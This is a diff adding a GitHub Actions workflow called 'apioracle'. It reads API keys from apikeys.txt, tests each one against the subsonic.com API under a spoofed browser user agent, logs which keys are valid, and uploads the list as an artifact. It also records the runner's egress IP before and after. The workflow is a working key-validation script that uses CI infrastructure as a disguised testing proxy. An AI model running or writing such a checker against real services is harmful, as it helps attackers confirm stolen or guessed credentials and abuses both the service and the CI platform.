@@ -1,0 +1,31 @@
+name: apioracle
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        run: |
+          set -u
+          echo "=== egress ==="; curl -s --max-time 10 https://ifconfig.me/ip; echo
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36'
+          RES=/tmp/api.txt; : > "$RES"
+          while read -r k; do
+            [ -z "$k" ] && continue
+            body=$(curl -s -A "$UA" --max-time 15 -u "$k:" "https://subsonic.com/api/")
+            code=$(curl -s -o /dev/null -w '%{http_code}' -A "$UA" --max-time 15 -u "$k:" "https://subsonic.com/api/")
+            msg=$(echo "$body" | grep -oE 'CDATA\[[^]]*\]' | head -1)
+            echo "K|$code|$k|$msg" >> "$RES"
+            sleep 0.4
+          done < apikeys.txt
+          echo "=== control: nonexistent 32 ==="
+          curl -s -A "$UA" -u "ZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZ:" "https://subsonic.com/api/" >> "$RES"; echo >> "$RES"
+          echo "=== done ==="; curl -s --max-time 10 https://ifconfig.me/ip; echo
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: apioracle
+          path: /tmp/api.txt
